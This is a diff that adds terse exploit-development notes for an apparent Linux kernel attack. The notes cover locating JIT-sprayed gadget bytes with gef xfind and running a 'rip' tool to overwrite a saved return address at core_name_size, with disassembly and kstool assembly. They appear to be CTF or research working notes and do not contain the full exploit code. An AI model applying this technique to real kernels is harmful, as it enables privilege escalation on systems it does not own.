@@ -1,0 +1,29 @@
+for entry, we are looking for a onegadget address that lands us at
+d8 f7                 fdiv st(7)
+d8 d1                 fcom st(1)
+e8 e9 80 00 00        call +0x80ee
+
+and notably, not
+   0xffffffffc0922104:	fdiv   st,st(7)
+   0xffffffffc0922106:	fsubr  st,st(1)
+   0xffffffffc0922108:	pop    rbp
+
+use something like:
+gef> xfind --hex "e8 e9 80 00 00" 0xffffffffc0601000-0xffffffffc0801000
+
+take one of the results near the end, so we don't have to slide much
+from that result, subtract a bit, so we're in the middle of the `fdiv   st,st(7)`
+
+you edit rip.c . you recompile it into rip, then you run
+       // saved return addr value   // where to write
+./rip -r 0xffffffff817394e3 -t 0xffffffff838226f8 > filters.rip.inc
+
+target should be `&core_name_size`.
+
+to break at the final payload do
+ kstool x64 'fnsave [rax]'
+fnsave [rax] = [ dd 30 ]
+gef> xfind --hex 'dd 30' 0xffffffffc0802000-0xffffffffc0a02000
+then probably the last result. you'll know it by the `leave`
+
+the start is at around that addr - 0xff
